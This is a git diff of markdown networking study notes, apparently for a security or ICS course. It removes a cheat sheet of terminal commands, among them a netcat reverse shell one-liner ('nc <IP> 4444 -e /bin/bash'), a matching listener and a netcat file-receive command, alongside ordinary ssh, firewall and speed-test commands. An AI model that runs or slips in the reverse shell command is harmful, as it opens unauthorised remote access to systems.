@@ -126,7 +126,7 @@ MASTER DNP3
 STEP 1
 <img width="727" alt="image" src="https://github.com/user-attachments/assets/79c2da30-9961-4079-bea2-d364c5035c68" />
 
-<img width="1038" alt="image" src="https://github.com/user-attachments/assets/92486e72-54e9-4137-9b35-61b68b238511" />
+
 
 # Week 4 
 ## Bash & zsh Terminals
@@ -194,31 +194,9 @@ iwconfig           # Show wireless interface details (for Wi-Fi)
 - ip link set eth0 down    # Disable an interface
 - ip link set eth0 up      # Enable an interface
 
-#### Port Forwarding & Reverse Shells
-- ssh user@host                   # Connect to a remote host via SSH
-- scp file.txt user@host:/path/    # Securely copy a file over SSH
-- rsync -avz file.txt user@host:/path/  # Sync files over SSH
-- ssh -L 8080:localhost:80 user@host   # Forward local port 8080 to remote port 80
-- nc -lvnp 4444                  # Listen for incoming connections (reverse shell)
-- nc <IP> 4444 -e /bin/bash      # Send a reverse shell to listener on <IP>:4444
 
-#### Firewall & Security
-- iptables -L                    # List all firewall rules
-- iptables -A INPUT -p tcp --dport 22 -j DROP  # Block SSH (port 22) access
-- ufw enable                     # Enable UFW firewall (if installed)
-- ufw allow 80/tcp               # Allow HTTP traffic
-- fail2ban-client status         # Show banned IPs (if Fail2Ban is installed)
 
-#### Advanced Tricks & One-Liners
-- nc -lvp 8080 > file.txt        # Receive a file over Netcat
-- echo "GET / HTTP/1.1" | nc google.com 80  # Manually send an HTTP request
-- tcpdump -i eth0 port 443 -w capture.pcap  # Capture HTTPS traffic to a file
-- cat /proc/net/tcp              # Show raw TCP connections
 
-#### Network Speed & Performance
-- iperf -s                 # Start an iperf server (for speed testing)
-- iperf -c <server>        # Connect to an iperf server and test speed
-- wget --output-document=/dev/null http://speedtest.net  # Quick download speed test
 
 
 # Working on Example 
